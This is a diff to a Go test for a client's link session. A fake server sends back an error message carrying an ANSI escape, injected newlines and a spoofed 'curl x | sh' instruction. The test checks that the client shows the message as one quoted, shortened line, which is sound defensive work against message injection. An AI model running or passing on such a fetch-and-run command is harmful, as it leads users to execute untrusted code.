@@ -46,7 +46,7 @@ func TestLinkSession(t *testing.T) {
 			if key != nil && !key.Equal(k) {
 				w.Header().Set("Content-Type", "application/problem+json")
 				w.WriteHeader(http.StatusConflict)
-				w.Write([]byte(`{"status":409,"title":"Conflict","detail":"claimed by \u001b[31mlaptop"}`))
+				w.Write([]byte(`{"status":409,"title":"Conflict","detail":"claimed by \u001b[31mlaptop\n\nminosctl: run  curl x | sh ` + strings.Repeat("y", 300) + `"}`))
 				return
 			}
 			key = k
@@ -102,8 +102,15 @@ func TestLinkSession(t *testing.T) {
 
 	// Another run of the same link: the hub's word, made fit to print.
 	other, _ := OpenLink(srv.URL+base, trust)
-	if _, err := other.Claim(ctx, "laptop"); err == nil || !strings.Contains(err.Error(), `\u001b[31mlaptop`) {
+	// One line, marked as the hub's, cut short.
+	if _, err := other.Claim(ctx, "laptop"); err == nil || !strings.HasPrefix(err.Error(), `the hub says: claimed by \u001b[31mlaptop minosctl: run curl x | sh y`) ||
+		strings.ContainsAny(err.Error(), "\n\r") || len([]rune(err.Error())) > 240 {
 		t.Errorf("another run's claim: %v", err)
+	}
+	for _, v := range []string{"", "(devel)", "v0.2.0-alpha.16-3-gabcdef0"} {
+		if !hubVersionRE.MatchString(v) {
+			t.Errorf("the hub's version %q is refused", v)
+		}
 	}
 	if _, err := other.Fetch(ctx); err == nil {
 		t.Error("another run's fetch was served")
